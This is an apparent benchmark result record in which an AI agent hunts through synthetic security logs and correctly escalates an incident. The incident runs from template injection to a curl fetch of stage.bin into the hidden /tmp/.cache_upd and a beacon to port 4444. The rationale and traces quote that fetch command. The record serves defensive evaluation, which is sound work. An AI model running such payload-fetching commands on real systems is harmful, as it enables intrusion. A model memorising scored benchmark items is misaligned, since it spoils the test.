@@ -1,0 +1,224 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "2a8de51428a1a3cb",
+  "timestamp_utc": "2026-12-28T11:36:41.359339+00:00",
+  "model_id": "workers-ai/@cf/deepseek-ai/deepseek-v4.1-flash-1017",
+  "model_slug": "cf-deepseek-v4.1-flash",
+  "model_display_name": "DeepSeek V4.1 Flash",
+  "provider": "workers-ai",
+  "track": "autonomous_hunt",
+  "scenario_id": "ta0002_tp_webserver_lotl_script_exec",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "verdict": "escalated",
+    "confidence": 0.97,
+    "primary_entity": "app-web-07",
+    "tactic_id": "TA0002",
+    "technique_ids": [
+      "T1190",
+      "T1059.004",
+      "T1105",
+      "T1036.005",
+      "T1071.001"
+    ],
+    "cited_evidence_ids": [
+      "ev_ta0002_tp_001",
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "benign_analysis": "Strongest benign explanation: this was a sanctioned deployment or an application feature that shells out to fetch an update. Tested and refuted on four points. (1) Charter and memory state app-web-07 runs immutable containers/JARs, all deployments go through svc-deploy, zero changes were scheduled, and www-data has no shell execution use cases — yet a query for any svc-deploy actor, cmd_line, or 'deploy' string across 13:00-15:00Z returned zero rows, so no deployment process drove this. (2) The binary was written to a hidden dotfile path /tmp/.cache_upd (prevalence 2/11 events, only this incident) and executed with --daemon, which is not a pattern of a legitimate package/update manager (those use /var/tmp, /opt, or package tooling with signatures). (3) The download source 198.51.100.120 is a rare external IP (1 event as a destination, 9.09% prevalence) that is simultaneously the source of a WAF-flagged template-expression injection POST to /api/v1/report/render two seconds earlier — a legitimate artifact mirror would not be attacking the app. (4) The process tree java -> sh -> curl -> unsigned binary -> outbound TCP :4444 is a textbook reverse-shell/C2 pattern, and www-data's entire observed history (4 events, all within 6 seconds) is this chain, i.e. no baseline of legitimate shell use exists to explain it. No benign hypothesis survives.",
+    "rationale": "At 14:04:10Z Cloudflare WAF recorded a suspicious POST from 198.51.100.120 to https://portal.acme-corp.example/api/v1/report/render containing a template-expression payload (ev_ta0002_tp_001). Two seconds later on app-web-07, the java web worker spawned /bin/sh -c \"curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd\" under www-data (ev_ta0002_tp_002), auditd logged creation of the hidden executable /tmp/.cache_upd by www-data (ev_ta0002_tp_003), the unsigned binary was launched as \"/tmp/.cache_upd --daemon\" (ev_ta0002_tp_004), and it immediately opened an outbound TCP connection to 198.51.100.120:4444 (ev_ta0002_tp_005). This is server-side template injection leading to remote code execution, ingress tool transfer, masquerading via a hidden dotfile name, and C2 beaconing on a common reverse-shell port. No svc-deploy or change-ticket activity exists in the surrounding hour, contradicting the only plausible benign explanation. Immediate action: isolate app-web-07, block 198.51.100.120, capture /tmp/.cache_upd for hashing, and hunt for the same IP/payload on other web workers."
+  },
+  "scores": {
+    "overall": 1.0,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0002_tp_001",
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 1.0,
+    "brier_score": 0.0009,
+    "soar_safety": null,
+    "soar_violation": false,
+    "tool_calls_total": 13,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 29605,
+    "completion_tokens": 2479,
+    "cached_tokens": 24128,
+    "neurons": 432.96972274780273,
+    "cost_usd": 0.004762659999999999,
+    "api_calls": 5,
+    "latency_ms": 19259.21
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Opening pivot: enumerate all events on app-web-07 in the 14:00-14:30Z window to see the process tree and confirm/refute the java->sh->curl->/tmp/.cache_upd chain."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Opening pivot: enumerate all events on app-web-07 in the 14:00-14:30Z window to see the process tree and confirm/refute the java->sh->curl->/tmp/.cache_upd chain."
+    },
+    {
+      "turn": 1,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\" AS src, \"actor.user.name\" AS actor, \"process.parent_process.name\" AS pparent, \"process.name\" AS pname, \"process.cmd_line\" AS cmd, \"file.path\" AS fpath, \"dst_endpoint.ip\" AS dip, \"query.hostname\" AS qhost FROM events WHERE \"device.hostname\"='app-web-07' AND timestamp >= '2026-12-27T14:00:00Z' AND timestamp <= '2026-12-27T14:30:00Z' ORDER BY timestamp"
+      },
+      "ok": true,
+      "row_count": 8,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_002\", \"timestamp\": \"2026-12-27T14:04:12Z\", \"class_uid\": 1007, \"src\": \"crowdstrike_edr\", \"actor\": \"www-data\", \"pparent\": \"java\", \"pname\": \"sh\", \"cmd\": \"/bin/sh -c curl -sS http://198.51.100.120/stag"
+    },
+    {
+      "turn": 2,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Confirmed the java->sh->curl->/tmp/.cache_upd chain (ev_ta0002_tp_002/003/004/005) under www-data. Next: test the benign explanation — is 198.51.100.120 a sanctioned deploy source, and did svc-deploy or any change ticket drive this? Also look for the initial access vector in WAF logs."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Confirmed the java->sh->curl->/tmp/.cache_upd chain (ev_ta0002_tp_002/003/004/005) under www-data. Next: test the benign explanation — is 198.51.100.120 a sanctioned deploy source, and did svc-deploy or any change ticket drive this? Also lo"
+    },
+    {
+      "turn": 2,
+      "tool_name": "get_prevalence",
+      "arguments": {
+        "field": "dst_endpoint.ip",
+        "value": "198.51.100.120"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"field\": \"dst_endpoint.ip\", \"value\": \"198.51.100.120\", \"count\": 1, \"total_events\": 11, \"percentage\": 9.09, \"prevalence_pct\": 9.09, \"distinct_values\": 2, \"sample_event_ids\": [\"ev_ta0002_tp_005\"]}"
+    },
+    {
+      "turn": 2,
+      "tool_name": "get_prevalence",
+      "arguments": {
+        "field": "file.path",
+        "value": "/tmp/.cache_upd"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"field\": \"file.path\", \"value\": \"/tmp/.cache_upd\", \"count\": 2, \"total_events\": 11, \"percentage\": 18.18, \"prevalence_pct\": 18.18, \"distinct_values\": 6, \"sample_event_ids\": [\"ev_ta0002_tp_003\", \"ev_ta0002_tp_004\"]}"
+    },
+    {
+      "turn": 2,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\" AS src, \"actor.user.name\" AS actor, \"process.name\" AS pname, \"process.cmd_line\" AS cmd, \"device.hostname\" AS host, \"http_request.url.url_string\" AS url, \"src_endpoint.ip\" AS sip, message FROM events WHERE (\"actor.user.name\" ILIKE '%svc-deploy%' OR \"process.cmd_line\" ILIKE '%svc-deploy%' OR \"process.cmd_line\" ILIKE '%deploy%') AND timestamp >= '2026-12-27T13:00:00Z' AND timestamp <= '2026-12-27T15:00:00Z' ORDER BY timestamp LIMIT 40"
+      },
+      "ok": true,
+      "row_count": 0,
+      "output_preview": "{\"ok\": true, \"rows\": [], \"total_matched\": 0, \"error\": null, \"executed_sql\": \"SELECT * FROM (SELECT id, timestamp, class_uid, \\\"metadata.log_source\\\" AS src, \\\"actor.user.name\\\" AS actor, \\\"process.name\\\" AS pname, \\\"process.cmd_line\\\" AS cm"
+    },
+    {
+      "turn": 2,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\" AS src, \"src_endpoint.ip\" AS sip, \"http_request.url.url_string\" AS url, \"device.hostname\" AS host, severity_id, message FROM events WHERE \"metadata.log_source\"='cloudflare_waf' AND timestamp >= '2026-12-27T13:30:00Z' AND timestamp <= '2026-12-27T14:30:00Z' ORDER BY timestamp LIMIT 40"
+      },
+      "ok": true,
+      "row_count": 3,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_001\", \"timestamp\": \"2026-12-27T14:04:10Z\", \"class_uid\": 4002, \"src\": \"cloudflare_waf\", \"sip\": \"198.51.100.120\", \"url\": \"https://portal.acme-corp.example/api/v1/report/render\", \"host\": null, \"severi"
+    },
+    {
+      "turn": 3,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "WAF shows 198.51.100.120 POSTing a template-expression payload to /api/v1/report/render at 14:04:10Z, 2s before the shell spawn — consistent with SSTI/RCE initial access. No deploy/svc-deploy activity exists anywhere in the hour. Final checks: entity history for www-data and the attacker IP, plus whether the IP touched other hosts."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "WAF shows 198.51.100.120 POSTing a template-expression payload to /api/v1/report/render at 14:04:10Z, 2s before the shell spawn — consistent with SSTI/RCE initial access. No deploy/svc-deploy activity exists anywhere in the hour. Final chec"
+    },
+    {
+      "turn": 3,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "www-data"
+      },
+      "ok": true,
+      "row_count": 4,
+      "output_preview": "{\"entity\": \"www-data\", \"event_count\": 4, \"first_seen\": \"2026-12-27T14:04:12Z\", \"last_seen\": \"2026-12-27T14:04:18Z\", \"log_sources\": [\"crowdstrike_edr\", \"linux_auditd\"], \"event_ids\": [\"ev_ta0002_tp_002\", \"ev_ta0002_tp_003\", \"ev_ta0002_tp_004\""
+    },
+    {
+      "turn": 3,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "198.51.100.120"
+      },
+      "ok": true,
+      "row_count": 3,
+      "output_preview": "{\"entity\": \"198.51.100.120\", \"event_count\": 3, \"first_seen\": \"2026-12-27T14:04:10Z\", \"last_seen\": \"2026-12-27T14:04:18Z\", \"log_sources\": [\"cloudflare_waf\", \"crowdstrike_edr\"], \"event_ids\": [\"ev_ta0002_tp_001\", \"ev_ta0002_tp_002\", \"ev_ta0002"
+    },
+    {
+      "turn": 3,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\" AS src, \"device.hostname\" AS host, \"actor.user.name\" AS actor, \"process.name\" AS pname, \"process.cmd_line\" AS cmd, \"file.hashes.sha256\" AS sha, \"dst_endpoint.ip\" AS dip, \"dst_endpoint.port\" AS dport, message FROM events WHERE \"process.name\" IN ('sh','bash','curl','wget','.cache_upd') OR \"file.path\"='/tmp/.cache_upd' OR \"dst_endpoint.ip\"='198.51.100.120' ORDER BY timestamp"
+      },
+      "ok": true,
+      "row_count": 4,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_002\", \"timestamp\": \"2026-12-27T14:04:12Z\", \"class_uid\": 1007, \"src\": \"crowdstrike_edr\", \"host\": \"app-web-07\", \"actor\": \"www-data\", \"pname\": \"sh\", \"cmd\": \"/bin/sh -c curl -sS http://198.51.100.120/s"
+    },
+    {
+      "turn": 4,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Chain fully corroborated: WAF SSTI POST from 198.51.100.120 -> java spawns sh -> curl stage.bin to hidden /tmp/.cache_upd -> unsigned binary run with --daemon -> outbound TCP to 198.51.100.120:4444. www-data has no prior history; no svc-deploy/deploy activity exists. Benign explanation refuted. Escalating."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Chain fully corroborated: WAF SSTI POST from 198.51.100.120 -> java spawns sh -> curl stage.bin to hidden /tmp/.cache_upd -> unsigned binary run with --daemon -> outbound TCP to 198.51.100.120:4444. www-data has no prior history; no svc-dep"
+    },
+    {
+      "turn": 5,
+      "tool_name": "submit_hunt_verdict",
+      "arguments": {
+        "verdict": "escalated",
+        "confidence": 0.97,
+        "primary_entity": "app-web-07",
+        "tactic_id": "TA0002",
+        "technique_ids": [
+          "T1190",
+          "T1059.004",
+          "T1105",
+          "T1036.005",
+          "T1071.001"
+        ],
+        "cited_evidence_ids": [
+          "ev_ta0002_tp_001",
+          "ev_ta0002_tp_002",
+          "ev_ta0002_tp_003",
+          "ev_ta0002_tp_004",
+          "ev_ta0002_tp_005"
+        ],
+        "benign_analysis": "Strongest benign explanation: this was a sanctioned deployment or an application feature that shells out to fetch an update. Tested and refuted on four points. (1) Charter and memory state app-web-07 runs immutable containers/JARs, all deployments go through svc-deploy, zero changes were scheduled, and www-data has no shell execution use cases — yet a query for any svc-deploy actor, cmd_line, or 'deploy' string across 13:00-15:00Z returned zero rows, so no deployment process drove this. (2) The binary was written to a hidden dotfile path /tmp/.cache_upd (prevalence 2/11 events, only this incident) and executed with --daemon, which is not a pattern of a legitimate package/update manager (those use /var/tmp, /opt, or package tooling with signatures). (3) The download source 198.51.100.120 is a rare external IP (1 event as a destination, 9.09% prevalence) that is simultaneously the source of a WAF-flagged template-expression injection POST to /api/v1/report/render two seconds earlier — a legitimate artifact mirror would not be attacking the app. (4) The process tree java -> sh -> curl -> unsigned binary -> outbound TCP :4444 is a textbook reverse-shell/C2 pattern, and www-data's entire observed history (4 events, all within 6 seconds) is this chain, i.e. no baseline of legitimate shell use exists to explain it. No benign hypothesis survives.",
+        "rationale": "At 14:04:10Z Cloudflare WAF recorded a suspicious POST from 198.51.100.120 to https://portal.acme-corp.example/api/v1/report/render containing a template-expression payload (ev_ta0002_tp_001). Two seconds later on app-web-07, the java web worker spawned /bin/sh -c \"curl -sS http://198.51.100.120/stage.bin -o /tmp/.cache_upd\" under www-data (ev_ta0002_tp_002), auditd logged creation of the hidden executable /tmp/.cache_upd by www-data (ev_ta0002_tp_003), the unsigned binary was launched as \"/tmp/.cache_upd --daemon\" (ev_ta0002_tp_004), and it immediately opened an outbound TCP connection to 198.51.100.120:4444 (ev_ta0002_tp_005). This is server-side template injection leading to remote code execution, ingress tool transfer, masquerading via a hidden dotfile name, and C2 beaconing on a common reverse-shell port. No svc-deploy or change-ticket activity exists in the surrounding hour, contradicting the only plausible benign explanation. Immediate action: isolate app-web-07, block 198.51.100.120, capture /tmp/.cache_upd for hashing, and hunt for the same IP/payload on other web workers."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
